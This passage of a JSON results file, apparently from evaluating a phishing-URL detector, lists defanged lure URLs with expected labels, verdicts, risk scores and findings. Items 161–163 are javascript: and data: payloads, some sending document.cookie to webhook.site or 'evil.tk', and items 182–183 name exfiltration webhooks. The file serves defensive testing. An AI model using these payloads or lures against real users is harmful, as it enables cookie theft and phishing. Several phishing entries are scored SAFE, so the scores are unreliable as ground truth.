+            "expected": "PHISHING",
+            "url": "hxxp://45[.]155[.]205[.]88:8443/webmail/login",
+            "category": "raw_ip",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 79,
+            "topFindings": [
+                "L4:Raw IP / Obfuscated Numeric Host",
+                "L5:Non-Standard Network Port",
+                "L6:High Hyphen / Digit Density in Domain"
+            ]
+        },
+        {
+            "id": 153,
+            "expected": "PHISHING",
+            "url": "hxxp://0x7f000001/admin/login",
+            "category": "raw_ip_obf",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 76,
+            "topFindings": [
+                "L4:Raw IP / Obfuscated Numeric Host",
+                "L6:High Hyphen / Digit Density in Domain",
+                "T4:Unencrypted HTTP Transport"
+            ]
+        },
+        {
+            "id": 154,
+            "expected": "PHISHING",
+            "url": "hxxp://2130706433/verify",
+            "category": "raw_ip_obf",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 76,
+            "topFindings": [
+                "L4:Raw IP / Obfuscated Numeric Host",
+                "L6:High Hyphen / Digit Density in Domain",
+                "T4:Unencrypted HTTP Transport"
+            ]
+        },
+        {
+            "id": 155,
+            "expected": "PHISHING",
+            "url": "hxxp://198[.]51[.]100[.]42:8080/update/BankSecurity.apk",
+            "category": "drive_by",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 95,
+            "topFindings": [
+                "C14:Direct Android APK Sideload Link",
+                "L4:Raw IP / Obfuscated Numeric Host",
+                "L5:Non-Standard Network Port"
+            ]
+        },
+        {
+            "id": 156,
+            "expected": "PHISHING",
+            "url": "hxxps://parcel-delivery-notice[.]xyz/files/TrackApp.apk",
+            "category": "drive_by",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "C14:Direct Android APK Sideload Link",
+                "L8:High-Abuse Top-Level Domain (.xyz)",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 157,
+            "expected": "PHISHING",
+            "url": "hxxps://tax-invoice-viewer[.]top/docs/Statement.exe",
+            "category": "drive_by",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "C14:Executable Archive Download (.exe)",
+                "L8:High-Abuse Top-Level Domain (.top)",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 158,
+            "expected": "PHISHING",
+            "url": "hxxps://zoom-meeting-patch[.]click/ClientInstaller.msi",
+            "category": "drive_by",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "C14:Executable Archive Download (.msi)",
+                "L8:High-Abuse Top-Level Domain (.click)",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 159,
+            "expected": "PHISHING",
+            "url": "hxxps://document-fax-scan[.]icu/Invoice_9921.scr",
+            "category": "drive_by",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "C14:Executable Archive Download (.scr)",
+                "L8:High-Abuse Top-Level Domain (.icu)",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 160,
+            "expected": "PHISHING",
+            "url": "hxxps://chrome-security-fix[.]work/UpdatePatch.bat",
+            "category": "drive_by",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "C14:Executable Archive Download (.bat)",
+                "L8:High-Abuse Top-Level Domain (.work)",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 161,
+            "expected": "PHISHING",
+            "url": "j4vascript:fetch('hxxps://webhook[.]site/exfil?c='+document[.]cookie)",
+            "category": "dangerous_scheme",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "Q1:Dangerous Executable URI Scheme",
+                "C16:Known Data-Exfiltration Webhook Endpoint"
+            ]
+        },
+        {
+            "id": 162,
+            "expected": "PHISHING",
+            "url": "j4vascript:document[.]location='hxxps://evil[.]tk/grab?'+document[.]cookie",
+            "category": "dangerous_scheme",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "Q1:Dangerous Executable URI Scheme"
+            ]
+        },
+        {
+            "id": 163,
+            "expected": "PHISHING",
+            "url": "data:text/html,<script>alert(1)</script>",
+            "category": "dangerous_scheme",
+            "verdict": "HIGHLY_MALICIOUS",
+            "policyAction": "BLOCK",
+            "riskScore": 92,
+            "topFindings": [
+                "Q1:Dangerous Executable URI Scheme"
+            ]
+        },
+        {
+            "id": 164,
+            "expected": "PHISHING",
+            "url": "intent://scan/",
+            "category": "dangerous_scheme",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 50,
+            "topFindings": [
+                "Q1:Android Intent URI Injection Risk",
+                "L1:Abnormally Long URL"
+            ]
+        },
+        {
+            "id": 165,
+            "expected": "PHISHING",
+            "url": "hxxps://secure-bank-portal[.]ngrok-free[.]app/login/otp",
+            "category": "abused_tunnel",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 68,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "L7:Credential / Urgency Lure Keywords",
+                "L6:High Hyphen / Digit Density in Domain"
+            ]
+        },
+        {
+            "id": 166,
+            "expected": "PHISHING",
+            "url": "hxxps://hr-payroll-update[.]trycloudflare[.]com/signin",
+            "category": "abused_tunnel",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 63,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 167,
+            "expected": "PHISHING",
+            "url": "hxxps://metamask-airdrop-claim[.]pages[.]dev/connect-wallet",
+            "category": "abused_tunnel",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 63,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 168,
+            "expected": "PHISHING",
+            "url": "hxxps://office365-auth-sync[.]workers[.]dev/password",
+            "category": "abused_tunnel",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 61,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 169,
+            "expected": "PHISHING",
+            "url": "hxxps://fedex-customs-clearance[.]vercel[.]app/pay-fee/login",
+            "category": "abused_tunnel",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 61,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 170,
+            "expected": "PHISHING",
+            "url": "hxxps://dhl-express-redelivery[.]netlify[.]app/verify-card",
+            "category": "abused_tunnel",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 61,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 171,
+            "expected": "PHISHING",
+            "url": "hxxps://irs-tax-refund-check[.]web[.]app/claim-form",
+            "category": "abused_tunnel",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 66,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "L7:Credential / Urgency Lure Keywords",
+                "L6:High Hyphen / Digit Density in Domain"
+            ]
+        },
+        {
+            "id": 172,
+            "expected": "PHISHING",
+            "url": "hxxps://citibank-alert-desk[.]firebaseapp[.]com/confirm",
+            "category": "abused_tunnel",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 61,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 173,
+            "expected": "PHISHING",
+            "url": "hxxps://my-router-admin[.]duckdns[.]org/auth/login.php",
+            "category": "abused_tunnel",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 66,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "L14:Phishing Kit Path Mimicry",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 174,
+            "expected": "PHISHING",
+            "url": "hxxps://webmail-quota-fix[.]blogspot[.]com/verify",
+            "category": "abused_tunnel",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 61,
+            "topFindings": [
+                "D4:Ephemeral Tunnel / Abused Free Hosting",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 175,
+            "expected": "PHISHING",
+            "url": "hxxps://bit[.]ly/3xVerifyParcel82",
+            "category": "shortener",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 44,
+            "topFindings": [
+                "L13:Opaque URL Shortener",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 176,
+            "expected": "PHISHING",
+            "url": "hxxps://tinyurl[.]com/urgent-bank-kyc",
+            "category": "shortener",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 48,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "L13:Opaque URL Shortener",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 177,
+            "expected": "PHISHING",
+            "url": "hxxps://t[.]co/freeCryptoClaim99",
+            "category": "shortener",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 44,
+            "topFindings": [
+                "L13:Opaque URL Shortener",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 178,
+            "expected": "PHISHING",
+            "url": "hxxps://is[.]gd/resetOtpNow",
+            "category": "shortener",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 44,
+            "topFindings": [
+                "L13:Opaque URL Shortener",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 179,
+            "expected": "PHISHING",
+            "url": "hxxps://news-portal[.]org/out?redirect=https://evil-login.tk/steal",
+            "category": "open_redirect",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 45,
+            "topFindings": [
+                "L13:Open-Redirect Query Parameter",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 180,
+            "expected": "PHISHING",
+            "url": "hxxps://shop-site[.]net/auth?next=https://credential-grab.xyz/signin",
+            "category": "open_redirect",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 45,
+            "topFindings": [
+                "L13:Open-Redirect Query Parameter",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 181,
+            "expected": "PHISHING",
+            "url": "hxxps://events[.]edu/jump?url=//phish-mirror.top/login",
+            "category": "open_redirect",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 45,
+            "topFindings": [
+                "L13:Open-Redirect Query Parameter",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 182,
+            "expected": "PHISHING",
+            "url": "hxxps://api[.]telegram[.]org/bot123456:ABC/sendMessage?chat_id=999",
+            "category": "exfil",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 51,
+            "topFindings": [
+                "C16:Known Data-Exfiltration Webhook Endpoint",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 183,
+            "expected": "PHISHING",
+            "url": "hxxps://discord[.]com/api/webhooks/111222/abcdef",
+            "category": "exfil",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 51,
+            "topFindings": [
+                "C16:Known Data-Exfiltration Webhook Endpoint",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 184,
+            "expected": "PHISHING",
+            "url": "hxxps://compromised-shop[.]com/wp-includes/secure-login.php",
+            "category": "kit_path",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 49,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "L14:Phishing Kit Path Mimicry",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 185,
+            "expected": "PHISHING",
+            "url": "hxxps://mail-portal-help[.]net/owa/auth/logon.php",
+            "category": "kit_path",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 32,
+            "topFindings": [
+                "L14:Phishing Kit Path Mimicry",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 186,
+            "expected": "PHISHING",
+            "url": "hxxps://parcel-customs-fee[.]click/pay-now",
+            "category": "generic_high_tld",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 31,
+            "topFindings": [
+                "L8:High-Abuse Top-Level Domain (.click)",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 187,
+            "expected": "PHISHING",
+            "url": "hxxps://payroll-hr-bonus[.]work/login.php",
+            "category": "generic_high_tld",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 55,
+            "topFindings": [
+                "L14:Phishing Kit Path Mimicry",
+                "L8:High-Abuse Top-Level Domain (.work)",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 188,
+            "expected": "PHISHING",
+            "url": "hxxps://tax-refund-claim[.]icu/verify",
+            "category": "generic_high_tld",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 58,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.icu)",
+                "L9:High Domain Entropy (DGA-Like)"
+            ]
+        },
+        {
+            "id": 189,
+            "expected": "PHISHING",
+            "url": "hxxps://hr-benefits-update[.]monster/password",
+            "category": "generic_high_tld",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 55,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "L8:High-Abuse Top-Level Domain (.monster)",
+                "L9:High Domain Entropy (DGA-Like)"
+            ]
+        },
+        {
+            "id": 190,
+            "expected": "PHISHING",
+            "url": "hxxps://parking-ticket-fine[.]loan/confirm-card",
+            "category": "generic_high_tld",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 44,
+            "topFindings": [
+                "L8:High-Abuse Top-Level Domain (.loan)",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 191,
+            "expected": "PHISHING",
+            "url": "hxxps://utility-disconnect-notice[.]top/urgent-pay",
+            "category": "generic_high_tld",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 44,
+            "topFindings": [
+                "L8:High-Abuse Top-Level Domain (.top)",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 192,
+            "expected": "PHISHING",
+            "url": "hxxps://courier-missed-delivery[.]xyz/schedule",
+            "category": "generic_high_tld",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 31,
+            "topFindings": [
+                "L8:High-Abuse Top-Level Domain (.xyz)",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 193,
+            "expected": "PHISHING",
+            "url": "hxxps://toll-road-unpaid-fee[.]support/invoice",
+            "category": "generic_high_tld",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 54,
+            "topFindings": [
+                "L8:High-Abuse Top-Level Domain (.support)",
+                "L6:High Hyphen / Digit Density in Domain",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 194,
+            "expected": "PHISHING",
+            "url": "hxxps://netflix-billing-hold[.]com/update-payment",
+            "category": "generic_com_brand",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 195,
+            "expected": "PHISHING",
+            "url": "hxxps://dhl-parcel-customs-hold[.]com/track-pay",
+            "category": "generic_com_brand",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 41,
+            "topFindings": [
+                "L6:High Hyphen / Digit Density in Domain",
+                "L9:High Domain Entropy (DGA-Like)",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 196,
+            "expected": "PHISHING",
+            "url": "hxxps://fedex-delivery-reschedule[.]net/confirm",
+            "category": "generic_com_brand",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 197,
+            "expected": "PHISHING",
+            "url": "hxxps://usps-address-missing[.]org/redelivery",
+            "category": "generic_com_brand",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 198,
+            "expected": "PHISHING",
+            "url": "hxxps://irs-stimulus-rebate[.]org/claim-tax",
+            "category": "generic_com_brand",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 199,
+            "expected": "PHISHING",
+            "url": "hxxps://linkedin-profile-suspended[.]net/appeal",
+            "category": "generic_com_brand",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 25,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 200,
+            "expected": "PHISHING",
+            "url": "hxxps://instagram-copyright-notice[.]com/verify-badge",
+            "category": "generic_com_brand",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 41,
+            "topFindings": [
+                "L9:High Domain Entropy (DGA-Like)",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 201,
+            "expected": "PHISHING",
+            "url": "hxxps://facebook-security-check-2fa[.]net/login",
+            "category": "generic_com_brand",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 52,
+            "topFindings": [
+                "L6:High Hyphen / Digit Density in Domain",
+                "L9:High Domain Entropy (DGA-Like)",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        },
+        {
+            "id": 202,
+            "expected": "PHISHING",
+            "url": "hxxps://dropbox-shared-document[.]com/view-file",
+            "category": "generic_com_brand",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 27,
+            "topFindings": [
+                "L9:High Domain Entropy (DGA-Like)",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 203,
+            "expected": "PHISHING",
+            "url": "hxxps://docusign-invoice-ready[.]net/sign",
+            "category": "generic_com_brand",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 39,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "L9:High Domain Entropy (DGA-Like)",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 204,
+            "expected": "PHISHING",
+            "url": "hxxps://wells-fargo-card-locked[.]com/unlock",
+            "category": "generic_com_brand",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 42,
+            "topFindings": [
+                "L6:High Hyphen / Digit Density in Domain",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 205,
+            "expected": "PHISHING",
+            "url": "hxxps://bankofamerica-fraud-alert[.]net/confirm",
+            "category": "generic_com_brand",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 40,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "L9:High Domain Entropy (DGA-Like)",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 206,
+            "expected": "PHISHING",
+            "url": "hxxps://e-challan-traffic-fine-pay[.]com/citizen-portal",
+            "category": "generic_lure",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 28,
+            "topFindings": [
+                "L6:High Hyphen / Digit Density in Domain",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 207,
+            "expected": "PHISHING",
+            "url": "hxxps://electricity-bill-overdue[.]info/quickpay",
+            "category": "generic_lure",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 8,
+            "topFindings": [
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 208,
+            "expected": "PHISHING",
+            "url": "hxxps://sso-corporate-vpn-renew[.]com/portal",
+            "category": "generic_lure",
+            "verdict": "SAFE",
+            "policyAction": "ALLOW",
+            "riskScore": 28,
+            "topFindings": [
+                "L6:High Hyphen / Digit Density in Domain",
+                "D5:Not in Compact Local Tranco Subset",
+                "D8:First-Seen Domain on Device"
+            ]
+        },
+        {
+            "id": 209,
+            "expected": "PHISHING",
+            "url": "hxxps://helpdesk-ticket-99182[.]com/reset-password",
+            "category": "generic_lure",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 40,
+            "topFindings": [
+                "L9:High Domain Entropy (DGA-Like)",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 210,
+            "expected": "PHISHING",
+            "url": "hxxp://secure-webmail-upgrade[.]com/auth/login",
+            "category": "http_phish",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 58,
+            "topFindings": [
+                "L7:Credential / Urgency Lure Keywords",
+                "T4:Unencrypted HTTP Transport",
+                "L9:High Domain Entropy (DGA-Like)"
+            ]
+        },
+        {
+            "id": 211,
+            "expected": "PHISHING",
+            "url": "hxxps://login[.]secure[.]account[.]verify[.]session-portal[.]com/auth",
+            "category": "deep_sub_phish",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 60,
+            "topFindings": [
+                "L2:Excessive Subdomain Depth",
+                "L7:Credential / Urgency Lure Keywords",
+                "D5:Not in Compact Local Tranco Subset"
+            ]
+        },
+        {
+            "id": 212,
+            "expected": "PHISHING",
+            "url": "hxxps://x9k2m7q4p8z1v3b6n[.]com/login",
+            "category": "high_entropy_dga",
+            "verdict": "RISKY",
+            "policyAction": "WARN",
+            "riskScore": 54,
+            "topFindings": [
+                "L9:High Domain Entropy (DGA-Like)",
+                "L6:High Hyphen / Digit Density in Domain",
+                "L7:Credential / Urgency Lure Keywords"
+            ]
+        }
+    ]
+}
